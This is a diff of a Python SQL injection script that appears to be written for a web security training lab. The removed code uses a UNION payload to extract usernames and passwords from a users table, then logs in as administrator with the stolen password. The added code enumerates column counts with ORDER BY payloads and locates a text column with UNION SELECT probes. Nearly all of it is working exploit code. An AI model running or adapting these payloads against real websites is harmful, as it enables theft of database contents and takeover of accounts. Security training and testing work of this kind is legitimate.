@@ -8,44 +8,48 @@ urllib3.disable_warnings(urllib3.exceptions.InsecureRequestWarning)
 
 proxies={'http':'http://127.0.0.1:8080','https':'http://127.0.0.1:8080'}
 
-def get_csrf_token(s,url):
-	r=s.get(url,verify=False,proxies=proxies)
-	soup=BeautifulSoup(r.text,'html.parser')
-	csrf=soup.find("input",{"name":"csrf"})['value']
-	print(csrf)
-	return csrf
+def sqli_num_columns(s,url):
+	path="/filter?category=Accessories"
+	for i in range(1,10):
+		payload=f"' order by {i}-- -"
+		payload_enc=urllib.parse.quote(payload)
+		print(payload_enc)
+		r=s.get(url+path+payload_enc,verify=False,proxies=proxies)
+		if "500" in str(r.status_code):
+			print(f"[+] Congratulations Sqli payload was successful and the number of columns is {i-1}")
+			return i-1
+		else:
+			print(f"[+] {i} is the current value of columns")
 
-def sqli_union_retrieve_data(s,url):
+def sqli_find_text_column(s,url,num_col):
 	path="/filter?category=Pets"
-	payload="' union select username,password from users-- -"
-	payload_enc=urllib.parse.quote(payload)
-	print(payload_enc)
-	r=s.get(url+path+payload_enc,verify=False,proxies=proxies)
-	print(r.text)
-	soup=BeautifulSoup(r.text,'html.parser')
-	password=soup.find(string=re.compile(r".*administrator.*")).parent.find_next('td').contents[0]
-	if password:
-		print(f"[+] Congratulations Sqli payload was successful and the password is {password}")
-		return password
-	else:
-		print("[+] Payload was not successful")
+	for i in range(1,num_col+1):
+		string="'RUGWTP'"
+		list=["NULL"]*num_col
+		list[i-1]=string
+		payload=f"' union select "+','.join(list)+"-- -"
+		payload_enc=urllib.parse.quote(payload)
+		print(payload)
+		r=s.get(url+path+payload_enc,verify=False,proxies=proxies)
+		res=r.text
+		soup = BeautifulSoup(res, 'html.parser')
+		code=string.strip('\'')
+		if soup.body:
+			result = soup.body.find(string=code)
+			if result:
+				print(f"[+] Congratulations! SQLi payload was successful.")
+				print(f"[+] The column containing text is: {i}")
+				break
+			else:
+				print(f"[-] Text '{code}' not found in body for column {i}")
+		else:
+			print(f"[!] Warning: Response for column {i} had no <body> tag. (Status: {r.status_code})")
 
-def sqli_login(s,url):
-	login_url=url+'/login'
-	password=sqli_union_retrieve_data(s,url)
-	print(login_url)
-	csrf=get_csrf_token(s,login_url)
-	data={'csrf':csrf,'username':'administrator','password':password}
-	r=s.post(login_url,data=data,verify=False,proxies=proxies)
-	print(r.text)
-	if "Log out" in r.text:
-		print("[+] Congratulations login was successful")
-	else:
-		print("[-] Failed login was not successful")
 if __name__ == "__main__":
 	if len(sys.argv) != 2:
 		print(f"[-] Usage python3 {sys.argv} https://vlunerablewebsite.com")
 		sys.exit(-1)
 	url=sys.argv[1].rstrip("/")
 	s=requests.Session()
-	sqli_login(s,url)
+	num_col=sqli_num_columns(s,url)
+	sqli_find_text_column(s,url,num_col)
